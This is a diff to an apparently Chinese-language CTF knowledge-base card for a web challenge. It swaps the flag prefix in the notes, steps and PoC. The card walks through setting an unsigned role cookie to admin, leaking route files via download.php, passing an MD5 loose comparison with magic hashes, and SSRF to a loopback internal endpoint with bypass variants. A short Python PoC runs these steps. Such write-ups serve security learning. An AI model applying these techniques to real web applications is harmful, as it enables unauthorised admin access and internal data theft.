@@ -24,7 +24,7 @@ updated: '2026-11-06'
 verification:
   verified_by: verifier-V127
   verified_at: '2026-11-06T04:22:46+08:00'
-  notes: 已对照原文核对：mail_user/mail_role 未签名 Cookie 改 admin、download.php 泄露 preview-readme/route-index、240610708/QNKCDZO 过双人复核、target_url 127.0.0.1/internal/report?view=flag&slot=last 回显 ISCC{ACxmCnWgL3C7LqWImKfgtK6h}，均与卡片一致。未验证点：PoC 未本机复跑；CTF 无组件版本；frontmatter 无 sources/source_url。
+  notes: 已对照原文核对：mail_user/mail_role 未签名 Cookie 改 admin、download.php 泄露 preview-readme/route-index、240610708/QNKCDZO 过双人复核、target_url 127.0.0.1/internal/report?view=flag&slot=last 回显 flag{ACxmCnWgL3C7LqWImKfgtK6h}，均与卡片一致。未验证点：PoC 未本机复跑；CTF 无组件版本；frontmatter 无 sources/source_url。
 url: /docs/ctf/web/ctf-web-unsigned-role-cookie-md5-magic-hash-ssrf-loopback/
 draft: false
 kb_aliases:
@@ -61,7 +61,7 @@ kb_aliases:
 2. 通过公开的 `download.php` 读取 `preview-readme.txt`、`route-index.txt`，拿到内部诊断别名（如 `final` 对应 `/internal/report`）。
 3. 构造双凭据 `token_a=240610708`、`token_b=QNKCDZO`，满足 `md5($a)==md5($b)` 且两者不同。
 4. 设置 `target_url=http://127.0.0.1/internal/report?view=flag&slot=last`，用 URL 编码整体提交，避免 `&` 被拆字段。
-5. 从响应结果区正则提取 `ISCC{...}`；若预览器有协议/域名白名单，尝试 `localhost`、`[::1]`、十进制 IP、`127.1` 等变体。
+5. 从响应结果区正则提取 `flag{...}`；若预览器有协议/域名白名单，尝试 `localhost`、`[::1]`、十进制 IP、`127.1` 等变体。
 
 ## PoC
 
@@ -77,7 +77,7 @@ r = s.post("http://target:49103/admin.php", data={
     "token_b": "QNKCDZO",
     "target_url": "http://127.0.0.1/internal/report?view=flag&slot=last",
 }, timeout=10)
-print(re.search(r"(ISCC\{[^<\s]+\})", r.text).group(1))
+print(re.search(r"(flag\{[^<\s]+\})", r.text).group(1))
 ```
 
 ## 变体与关联
